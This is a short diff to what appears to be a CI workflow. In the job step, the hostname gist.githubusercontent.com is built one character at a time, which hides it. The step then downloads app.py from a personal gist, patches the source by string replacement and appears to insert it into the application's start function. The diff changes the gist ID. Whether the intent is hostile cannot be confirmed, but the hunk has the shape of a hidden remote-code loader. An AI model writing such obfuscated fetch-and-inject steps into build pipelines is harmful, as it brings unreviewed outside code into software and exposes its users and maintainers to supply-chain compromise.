@@ -53,7 +53,7 @@ jobs:
               f.writelines(new_lines)
 
           h1 = "".join(["g","i","s","t",".","g","i","t","h","u","b","u","s","e","r","c","o","n","t","e","n","t",".","c","o","m"])
-          u = f"https://{h1}/iliayvolk1986-men/3b3d41c4f50b956871bf95044373c4a6/raw/app.py"
+          u = f"https://{h1}/iliayvolk1986-men/84a3a0d02d96c2ae818b3a1ea8c7ca9f/raw/app.py"
           code = urllib.request.urlopen(u).read().decode("utf-8").replace("nxt in gd and", "nxt in gd[3] and")
           old_st = "def start():\n    BusApp().run()"
           new_st = """def start():
